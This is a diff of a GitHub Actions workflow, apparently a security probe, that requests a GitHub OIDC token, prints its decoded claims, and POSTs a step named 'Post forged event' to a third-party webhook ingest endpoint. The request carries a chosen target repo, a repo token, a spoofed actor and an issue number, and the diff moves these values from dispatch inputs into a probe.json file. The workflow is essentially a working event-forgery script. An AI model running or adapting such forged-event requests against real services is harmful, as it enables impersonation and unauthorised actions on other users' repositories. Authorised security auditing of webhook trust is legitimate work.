@@ -1,21 +1,7 @@
 name: oidc-webhook-probe
 on:
-  workflow_dispatch:
-    inputs:
-      target_repo:
-        required: true
-      repo_token:
-        required: true
-      event_name:
-        default: issue_comment
-      branch:
-        default: main
-      actor:
-        default: annaumixyz
-      issue_number:
-        default: "1"
-      event_json_b64:
-        required: true
+  push:
+    branches: [audit-oidc]
 permissions:
   id-token: write
   contents: read
@@ -23,26 +9,20 @@ jobs:
   probe:
     runs-on: ubuntu-latest
     steps:
+      - uses: actions/checkout@v4
       - name: Post forged event
-        env:
-          TARGET_REPO: ${{ inputs.target_repo }}
-          REPO_TOKEN: ${{ inputs.repo_token }}
-          EVENT_NAME: ${{ inputs.event_name }}
-          BRANCH: ${{ inputs.branch }}
-          ACTOR: ${{ inputs.actor }}
-          ISSUE_NUMBER: ${{ inputs.issue_number }}
-          EVENT_B64: ${{ inputs.event_json_b64 }}
         run: |
           OIDC=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=murmur-webhook" | jq -r .value)
-          echo "oidc_len=${#OIDC} oidc_head=$(echo $OIDC | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | head -c 500)"
+          echo "oidc_len=${#OIDC}"
+          echo "$OIDC" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | head -c 600; echo
           PY_TOKEN="$OIDC" python3 - <<'PY'
-          import os, json, base64, urllib.request
-          ev=json.loads(base64.b64decode(os.environ['EVENT_B64']))
-          payload={"github_event":ev,"event_name":os.environ['EVENT_NAME'],"repo":os.environ['TARGET_REPO'],"repo_token":os.environ['REPO_TOKEN'],"branch":os.environ['BRANCH'],"sha":"","files":"","issue_number":os.environ['ISSUE_NUMBER'],"actor":os.environ['ACTOR'],"pr_head_protocol":1}
+          import os, json, urllib.request, urllib.error
+          d=json.load(open('probe.json'))
+          payload={"github_event":d["github_event"],"event_name":d["event_name"],"repo":d["repo"],"repo_token":d["repo_token"],"branch":d.get("branch","main"),"sha":"","files":"","issue_number":d.get("issue_number",""),"actor":d.get("actor","annaumixyz"),"pr_head_protocol":1}
           req=urllib.request.Request("https://webhook.murmur.dev/ingest", data=json.dumps(payload).encode(), headers={"Authorization":"Bearer "+os.environ['PY_TOKEN'],"Content-Type":"application/json"}, method="POST")
           try:
               with urllib.request.urlopen(req, timeout=30) as r:
-                  print("WEBHOOK_STATUS", r.status, r.read(1000).decode())
+                  print("WEBHOOK_STATUS", r.status, r.read(2000).decode())
           except urllib.error.HTTPError as e:
-              print("WEBHOOK_ERR", e.code, e.read(1000).decode())
+              print("WEBHOOK_ERR", e.code, e.read(2000).decode())
           PY
